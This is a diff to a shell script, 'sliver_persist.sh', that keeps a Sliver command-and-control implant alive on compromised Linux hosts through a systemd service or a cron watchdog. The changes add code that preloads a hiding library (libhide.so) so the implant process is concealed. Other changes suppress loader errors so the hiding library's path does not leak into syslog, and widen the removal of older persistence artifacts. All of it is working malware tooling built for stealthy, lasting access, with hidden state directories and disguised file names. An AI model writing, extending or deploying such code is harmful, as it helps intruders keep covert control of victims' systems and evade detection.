@@ -1,5 +1,5 @@
 #!/bin/sh
-# sliver_persist.sh v1.4 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
+# sliver_persist.sh v1.5 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
 # 用法:
 #   sh sliver_persist.sh [--bin /tmp/.sysupd] [--name sysupd] [--token TOKEN]
 #                        [--method all|systemd|cron|uninstall] [--interval "*/2 * * * *"] [--dry-run]
@@ -20,6 +20,9 @@
 #         ② legacy guard/unit 名从 PROC 推（--name 带前导点时不再拼出 ..sysupd）
 #         ③ 拉起植入体用 env -u LDHIDE_BYPASS（只去这一个变量，别丢 LD_PRELOAD）
 #         ④ guard 与 systemd unit 显式注入 LD_PRELOAD（systemd 不读 /etc/environment；来源：安装会话 $LD_PRELOAD -> /etc/environment -> /usr/local/lib/libhide.so）
+#   v1.5: ① 安装器自己也 export LD_PRELOAD（它 setsid 拉起的第一个植入体此前裸跑）
+#         ② PRELOAD 逐项 -f 校验（失效路径会被 ld.so 每次往 stderr 喷错 -> cron 下进 syslog 泄露路径）
+#         ③ legacy 候选补原始 LNAME 变体（--name .sysupd 时 v1.2 可能生成过 ..sysupd-guard.sh / sys-.sysupd.service）
 set -u
 
 # 自举：libhide 下 dash 的 libc glob/readdir 会在进程内把隐藏项抹掉，必须让解释器进程一启动就带 bypass
@@ -84,6 +87,15 @@ fi
 if [ -z "$PRELOAD" ] && [ -f /usr/local/lib/libhide.so ]; then
     PRELOAD=/usr/local/lib/libhide.so
 fi
+# 逐项校验存在性（值可能多路径、也可能指向已删的 so）：失效路径会被 ld.so 每次启动往 stderr 喷
+# "ERROR: ld.so: object ... cannot be preloaded ... ignored."，cron 下会进 mail/syslog -> 把路径泄露进日志
+_pl_ok=""
+for _pl_tok in $PRELOAD; do
+    [ -f "$_pl_tok" ] && _pl_ok="$_pl_ok $_pl_tok"
+done
+PRELOAD=${_pl_ok# }
+# 安装器自己也要 export：它直接 setsid 拉起第一个植入体（guard 只负责之后的）——不 export 这个首实例就裸跑
+[ -n "$PRELOAD" ] && export LD_PRELOAD="$PRELOAD"
 STATE_DIR="/var/lib/.g-${TOKEN}"
 STATE_FILE="$STATE_DIR/state"
 LOG="/var/log/.g-${TOKEN}.log"
@@ -169,13 +181,13 @@ purge_legacy() {
         run "grep -vF '$PROC' '/etc/crontab.sliver-bak.$TOKEN' > /etc/crontab"
         log "legacy-cron-removed /etc/crontab"
     fi
-    for _lg in "/usr/local/lib/.${PROC#.}-guard.sh" "/usr/local/lib/.${NAME#.}-guard.sh" "$LEGACY_GUARD_PATH"; do
+    for _lg in "/usr/local/lib/.${PROC#.}-guard.sh" "/usr/local/lib/.${NAME#.}-guard.sh" "/usr/local/lib/.${NAME}-guard.sh" "$LEGACY_GUARD_PATH"; do
         if [ -f "$_lg" ]; then
             run "rm -f '$_lg'"
             log "legacy-guard-removed $_lg"
         fi
     done
-    for _lu in "sys-${PROC#.}.service" "sys-${NAME#.}.service" "$LEGACY_UNIT"; do
+    for _lu in "sys-${PROC#.}.service" "sys-${NAME#.}.service" "sys-${NAME}.service" "$LEGACY_UNIT"; do
         _lup="/etc/systemd/system/$_lu"
         if [ -f "$_lup" ]; then
             run "systemctl disable --now '$_lu' >/dev/null 2>&1"
